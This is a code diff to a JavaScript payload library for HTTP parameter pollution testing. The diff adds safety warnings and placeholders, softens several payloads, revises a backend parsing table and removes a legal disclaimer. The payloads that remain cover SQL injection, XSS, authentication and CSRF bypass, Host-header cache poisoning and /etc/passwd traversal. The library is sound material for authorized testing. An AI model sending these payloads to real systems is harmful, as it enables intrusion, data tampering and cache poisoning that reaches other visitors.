@@ -1,3 +1,7 @@
+const CHANGES_DATA = 'Changes data or signs in if it works. Use your own test account and test records only.'
+const POISONS_CACHE = 'Can leave a bad page in a shared cache that real visitors then receive. Keep a unique cb= value in every request so only you can hit the stored copy.'
+const HEAVY = 'Large or repeated requests can slow the target. Agree on limits first and start small.'
+
 const HTTP_PARAMETER_POLLUTION_CATEGORIES = {
   GET_POLLUTION: 'GET Parameter Pollution',
   POST_POLLUTION: 'POST Parameter Pollution',
@@ -24,7 +28,8 @@ Host: example.com`,
       payload: `GET /filter?id=1&id=2&id=3&id=999 HTTP/1.1
 Host: example.com
 
-Query string: ?id[]=1&id[]=2&id[]=admin`,
+GET /filter?id[]=1&id[]=2&id[]=999 HTTP/1.1
+Host: example.com`,
       explanation: 'Some backends interpret id[] as array parameter. Can be used to access multiple records or escalate privileges.'
     },
     {
@@ -42,22 +47,22 @@ Host: example.com`,
       explanation: 'Different encoding levels can bypass filter rules. Some backends decode multiple times, others inconsistently.'
     },
     {
-      name: 'GET Parameter Null Byte Injection',
+      name: 'GET Null Byte',
       description: 'Inject null bytes to truncate parameter handling',
       payload: `GET /download?file=document.pdf%00.txt HTTP/1.1
 Host: example.com`,
-      explanation: 'Null byte causes string termination in some languages. Bypasses extension checks or file type validation.'
+      explanation: 'Old runtimes cut the name at the null byte, so the extension check and the file system see different names. Current ones reject it.'
     }
   ],
 
   POST_POLLUTION: [
     {
       name: 'Basic POST Parameter Duplication',
+      warning: CHANGES_DATA,
       description: 'Duplicate POST parameters in request body',
       payload: `POST /login HTTP/1.1
 Host: example.com
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 60
 
 username=admin&username=victim&password=test&password=wrong`,
       explanation: 'POST parameter duplication can cause different backend systems to process different values, allowing bypass of authentication.'
@@ -68,24 +73,24 @@ username=admin&username=victim&password=test&password=wrong`,
       payload: `POST /api/update?id=1&id=999 HTTP/1.1
 Host: example.com
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 30
 
-id=2&action=delete&action=view`,
+id=2&action=view&action=edit`,
       explanation: 'Some backends merge GET and POST parameters. Can cause conflicting values that confuse backend logic.'
     },
     {
-      name: 'POST Parameter Repetition Attack',
-      description: 'Repeat same parameter many times to exploit buffer handling',
+      name: 'POST Repetition Check',
+      warning: HEAVY,
+      description: 'Send the same parameter many times',
       payload: `POST /api/validate HTTP/1.1
 Host: example.com
 Content-Type: application/x-www-form-urlencoded
 
-email=test@evil.com&email=test@evil.com&email=test@evil.com&...
-[repeat 1000 times]`,
-      explanation: 'Forces backend to handle repetition. May cause crashes, memory issues, or bypass validation logic.'
+email=tester%2B1@pentest.example&email=tester%2B2@pentest.example&email=tester%2B3@pentest.example&email=tester%2B4@pentest.example&email=tester%2B5@pentest.example&email=tester%2B6@pentest.example&email=tester%2B7@pentest.example&email=tester%2B8@pentest.example&email=tester%2B9@pentest.example&email=tester%2B10@pentest.example&email=tester%2B11@pentest.example&email=tester%2B12@pentest.example&email=tester%2B13@pentest.example&email=tester%2B14@pentest.example&email=tester%2B15@pentest.example&email=tester%2B16@pentest.example&email=tester%2B17@pentest.example&email=tester%2B18@pentest.example&email=tester%2B19@pentest.example&email=tester%2B20@pentest.example`,
+      explanation: 'Shows whether the server limits repeated parameters, and whether it handles 1 or 20 values, for example by sending 20 emails.'
     },
     {
       name: 'POST Form-Data Pollution',
+      warning: CHANGES_DATA,
       description: 'Duplicate parameters in multipart form data',
       payload: `POST /upload HTTP/1.1
 Host: example.com
@@ -104,12 +109,13 @@ admin
     },
     {
       name: 'POST Parameter Override',
+      warning: CHANGES_DATA,
       description: 'Place legitimate parameter before malicious duplicate',
       payload: `POST /profile HTTP/1.1
 Host: example.com
 Content-Type: application/x-www-form-urlencoded
 
-username=john_doe&username=admin&is_premium=false&is_premium=true&balance=100&balance=999999`,
+username=john_doe&username=admin&is_premium=false&is_premium=true`,
       explanation: 'First parameter passes security checks, second overrides backend logic depending on processing order.'
     }
   ],
@@ -152,12 +158,13 @@ Cookie: redirect=/safe; redirect=../admin; callback=/home; callback=../../sensit
   HEADER_INJECTION: [
     {
       name: 'Host Header Pollution',
+      warning: POISONS_CACHE,
       description: 'Inject multiple Host headers for cache poisoning',
-      payload: `GET / HTTP/1.1
+      payload: `GET /?cb={UNIQUE_VALUE} HTTP/1.1
 Host: example.com
-Host: attacker.com
-X-Forwarded-Host: attacker.com
-X-Original-Host: attacker.com`,
+Host: {CALLBACK_HOST}
+X-Forwarded-Host: {CALLBACK_HOST}
+X-Original-Host: {CALLBACK_HOST}`,
       explanation: 'Different systems may process different host headers. Can poison caches or bypass host-based access controls.'
     },
     {
@@ -168,7 +175,7 @@ Host: example.com
 Content-Type: application/json
 Content-Type: application/x-www-form-urlencoded
 
-{"payload": "json"}&payload=form`,
+{"payload": "json", "x": "&payload=form&y="}`,
       explanation: 'Backend may interpret body based on last Content-Type header, bypassing JSON/form validation.'
     },
     {
@@ -179,7 +186,7 @@ Host: example.com
 Authorization: Bearer VALID_TOKEN
 Authorization: Bearer INVALID_TOKEN
 X-API-Key: key1
-X-API-Key: ATTACKER_KEY`,
+X-API-Key: {YOUR_OTHER_KEY}`,
       explanation: 'Proxy or load balancer may process first auth, application may process second. Can bypass authentication.'
     },
     {
@@ -194,29 +201,28 @@ X-Client-IP: 127.0.0.1`,
       explanation: 'WAF or IP whitelist may take first header, application may take last. Can bypass IP-based restrictions.'
     },
     {
-      name: 'User-Agent Injection',
-      description: 'Inject malicious User-Agent with formatting attacks',
+      name: 'User-Agent Handling',
+      description: 'Send a marked User-Agent twice',
       payload: `GET / HTTP/1.1
 Host: example.com
-User-Agent: Mozilla/5.0; DROP TABLE users; --
-User-Agent: <script>alert(1)</script>
-X-Scanner: nmap; rm -rf /`,
-      explanation: 'User-Agent may be logged or displayed without proper escaping. Can lead to XSS or injection attacks.'
+User-Agent: rootbook-probe'"<b>test</b>
+User-Agent: rootbook-probe-2`,
+      explanation: 'Look for the marker in logs and admin pages. Bold text there means the value is not encoded.'
     }
   ],
 
   PARSING_CONFUSION: [
     {
-      name: 'Parameter Parsing Difference (IIS vs Apache)',
-      description: 'Exploit different parameter parsing between servers',
+      name: 'Semicolon as Separator',
+      description: 'Check whether ; starts a new parameter',
       payload: `GET /download?file=document.pdf;backup=../../etc/passwd HTTP/1.1
 Host: example.com`,
-      explanation: 'IIS treats semicolon as parameter separator, Apache ignores it. Can bypass path traversal filters on IIS.'
+      explanation: 'Some older Java, Perl, Ruby and Python stacks split on ; while the proxy in front does not, so the second parameter goes unchecked.'
     },
     {
       name: 'Parameter Delimiter Confusion',
       description: 'Mix different parameter delimiters',
-      payload: `GET /api?param1=value1&param2=value2;param3=PAYLOAD:param4=test HTTP/1.1
+      payload: `GET /api?param1=value1&param2=value2;param3=PAYLOAD HTTP/1.1
 Host: example.com`,
       explanation: 'Some backends accept both & and ; as delimiters. Can inject extra parameters to override values.'
     },
@@ -235,11 +241,11 @@ Host: example.com`,
       explanation: 'Tab (%09) and newline (%0a) can bypass parameter parsing in some frameworks.'
     },
     {
-      name: 'Parameter Fragment Interpretation',
-      description: 'Place payload in URL fragment for different processing',
-      payload: `GET /page#param=value&admin=true HTTP/1.1
+      name: 'Encoded Ampersand',
+      description: 'Add a parameter to a request the server makes for you',
+      payload: `GET /page?name=test%26admin%3Dtrue HTTP/1.1
 Host: example.com`,
-      explanation: 'Server vs client handling of fragments. Server doesn\'t see fragments, but JavaScript may process them differently.'
+      explanation: 'If the server pastes the decoded value into its own request to an internal API, that API sees an extra admin parameter.'
     }
   ],
 
@@ -254,7 +260,7 @@ Host: example.com`,
     {
       name: 'Encoding Parameter Bypass',
       description: 'Use parameter duplication with different encoding',
-      payload: `GET /filter?search=test&search=%3Cscript%3E&search=%2Fscript%3E HTTP/1.1
+      payload: `GET /filter?search=test&search=%3Cscript%3Ealert(1)&search=%3C%2Fscript%3E HTTP/1.1
 Host: example.com`,
       explanation: 'WAF may check raw parameters but backend decodes differently. Mixed encoding bypasses filters.'
     },
@@ -283,58 +289,65 @@ Host: example.com`,
 
   CACHE_POISONING: [
     {
-      name: 'Cache Key Collision',
-      description: 'Poison cache with alternative parameter values',
-      payload: `GET /api/user?user_id=123&cache_key=collision&attacker_id=456 HTTP/1.1
-Host: example.com
-Cache-Control: public`,
-      explanation: 'Cache may use different keys than backend. Duplicate parameters can collide in cache, serving poisoned content.'
+      name: 'Unkeyed Duplicate',
+      warning: POISONS_CACHE,
+      description: 'Check whether the cache ignores the second value',
+      payload: `GET /page?cb={UNIQUE_VALUE}&lang=en&lang=rootbook-probe HTTP/1.1
+Host: example.com`,
+      explanation: 'Send it twice, then ask for ?cb={UNIQUE_VALUE}&lang=en. If the probe text comes back, the cache treats both addresses as the same page.'
     },
     {
       name: 'UTF-8 Normalization Bypass',
+      warning: POISONS_CACHE,
       description: 'Use UTF-8 encoding variations to bypass cache',
-      payload: `GET /page?search=café&search=cafe%CC%81 HTTP/1.1
+      payload: `GET /page?cb={UNIQUE_VALUE}&search=caf%C3%A9&search=cafe%CC%81 HTTP/1.1
 Host: example.com`,
       explanation: 'Different UTF-8 normalization (é vs e + combining mark) creates different cache keys but same value.'
     },
     {
       name: 'Query String Reordering Cache Poison',
+      warning: POISONS_CACHE,
       description: 'Reorder parameters to create cache poisoning opportunity',
-      payload: `GET /product?id=123&price=9.99 vs /product?price=9.99&id=123 HTTP/1.1
+      payload: `GET /product?cb={UNIQUE_VALUE}&id=123&sort=name HTTP/1.1
+Host: example.com
+
+GET /product?cb={UNIQUE_VALUE}&sort=name&id=123 HTTP/1.1
 Host: example.com`,
-      explanation: 'Cache key may include query string order. Same content served from different parameter order.'
+      explanation: 'Different copies for the same page show that parameter order is part of the cache key.'
     },
     {
-      name: 'Parameter Value Overflow Poisoning',
-      description: 'Use excessive parameter values to poison cache',
-      payload: `GET /api?data=VERY_LONG_VALUE_REPEATED_MANY_TIMES&data=[repeated 10000 chars] HTTP/1.1
+      name: 'Long Value',
+      warning: HEAVY,
+      description: 'Check how the cache and the server handle a long value',
+      payload: `GET /api?cb={UNIQUE_VALUE}&data=short&data=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA HTTP/1.1
 Host: example.com`,
-      explanation: 'Large parameter values can cause cache to store different content than intended, affecting other users.'
+      explanation: 'A stored error page (such as 414 or 400) for a normal address is a cache problem. Raise the length step by step.'
     }
   ],
 
   FILTER_EVASION: [
     {
       name: 'Input Validation Duplicate Bypass',
+      warning: CHANGES_DATA,
       description: 'Bypass input validation with duplicate parameters',
       payload: `POST /api/user HTTP/1.1
 Host: example.com
 Content-Type: application/x-www-form-urlencoded
 
-email=blocked@evil.com&email=admin@company.com&action=create&action=delete`,
+email=allowed@pentest.example&email=blocked@pentest.example&action=create`,
       explanation: 'Validation may check first parameter, but backend processes last. Can bypass email/domain filters.'
     },
     {
       name: 'XSS Filter Evasion via Pollution',
       description: 'Bypass XSS filters using duplicate parameters',
-      payload: `GET /comment?text=normal&text=<img&text= src=x&text= onerror=alert(1)> HTTP/1.1
+      payload: `GET /comment?text=normal&text=<img&text=%20src=x&text=%20onerror=alert(1)> HTTP/1.1
 Host: example.com`,
       explanation: 'XSS filter may check individual parameters but not concatenated result. Fragments bypass detection.'
     },
     {
       name: 'SQL Injection Filter Evasion',
       description: 'Bypass SQL injection filters with parameter duplication',
-      payload: `GET /profile?id=1&id=%27 UNION SELECT&id=* FROM users&id=--& HTTP/1.1
+      payload: `GET /profile?id=1&id=1%20UNION%20SELECT%20version()/*&id=*/--%20- HTTP/1.1
 Host: example.com`,
       explanation: 'SQL filter may check individual parameters but backend concatenates them into valid SQL injection.'
     },
@@ -345,7 +358,7 @@ Host: example.com`,
 Host: example.com
 Content-Type: application/x-www-form-urlencoded
 
-csrf_token=VALID_TOKEN&csrf_token=INVALID_TOKEN&action=delete`,
+csrf_token=VALID_TOKEN&csrf_token=INVALID_TOKEN&action=view`,
       explanation: 'CSRF validation may use first token, action processing uses last parameters. Can bypass CSRF checks.'
     },
     {
@@ -388,50 +401,15 @@ export function searchPayloads(query) {
   );
 }
 
+// Defaults as described in the OWASP Web Security Testing Guide. Proxies, frameworks and settings
+// change them, so the page tells people to check the real target.
 export const BACKEND_PARSING_BEHAVIORS = [
-  { backend: 'PHP/Apache', behavior: 'Takes last parameter value', example: '?id=1&id=2 → id=2' },
-  { backend: 'JSP/Tomcat', behavior: 'Concatenates all values with comma', example: '?id=1&id=2 → id=1,2' },
-  { backend: '.NET/IIS', behavior: 'Takes first parameter value', example: '?id=1&id=2 → id=1' },
-  { backend: 'Python/Django', behavior: 'Returns list of values', example: '?id=1&id=2 → [1,2]' },
-  { backend: 'Node.js/Express', behavior: 'Behavior depends on middleware', example: '?id=1&id=2 → varies' },
-  { backend: 'Perl/CGI', behavior: 'Concatenates with \0 separator', example: '?id=1&id=2 → id=1\0id=2' }
+  { backend: 'PHP / Apache', behavior: 'Uses the last value', example: '?id=1&id=2 → 2' },
+  { backend: 'JSP, Servlet / Tomcat', behavior: 'getParameter() uses the first value', example: '?id=1&id=2 → 1' },
+  { backend: 'ASP.NET / IIS', behavior: 'Joins all values with a comma', example: '?id=1&id=2 → 1,2' },
+  { backend: 'Python / Django', behavior: 'GET["id"] uses the last value; getlist() returns all', example: '?id=1&id=2 → 2' },
+  { backend: 'Python / Flask', behavior: 'args["id"] uses the first value; getlist() returns all', example: '?id=1&id=2 → 1' },
+  { backend: 'Node.js / Express', behavior: 'Turns repeated values into an array', example: "?id=1&id=2 → ['1', '2']" },
+  { backend: 'Ruby on Rails', behavior: 'Uses the last value', example: '?id=1&id=2 → 2' },
+  { backend: 'Perl CGI / Apache', behavior: 'param() uses the first value in scalar context', example: '?id=1&id=2 → 1' }
 ];
-
-export const LEGAL_DISCLAIMER = `
-⚠️  LEGAL DISCLAIMER
-═════════════════════════════════════════════════════════════════════════════
-
-This HTTP Parameter Pollution generator is provided for EDUCATIONAL AND
-AUTHORIZED SECURITY TESTING PURPOSES ONLY.
-
-🚨 ILLEGAL USES:
-• Unauthorized testing on systems you don't own or have written permission to test
-• Bypassing security controls to gain unauthorized access
-• Cache poisoning attacks affecting other users
-• Denial of Service attacks through parameter pollution
-• Using this tool for fraud, data theft, or malicious purposes
-
-⚖️  CONSEQUENCES:
-• Criminal prosecution under computer fraud and abuse laws
-• Civil liability for damages to systems and affected users
-• Imprisonment and substantial fines
-• Permanent criminal record affecting employment
-• Company liability if used on business systems without authorization
-
-✅ LEGAL USES:
-• Authorized penetration testing with written documented permission
-• Security research on systems you own or control
-• Educational learning in authorized lab environments
-• Bug bounty programs with proper scope and authorization
-• Responsible vulnerability disclosure through proper channels
-
-By using this tool, you acknowledge:
-1. You have explicit written authorization to test any systems
-2. You understand the legal consequences of unauthorized access
-3. You will not use this for DoS attacks or cache poisoning affecting others
-4. You follow responsible disclosure practices
-5. You are solely responsible for any illegal use
-
-HTTP Parameter Pollution testing is subject to same laws as other
-web application security testing. Unauthorized access is illegal.
-`;
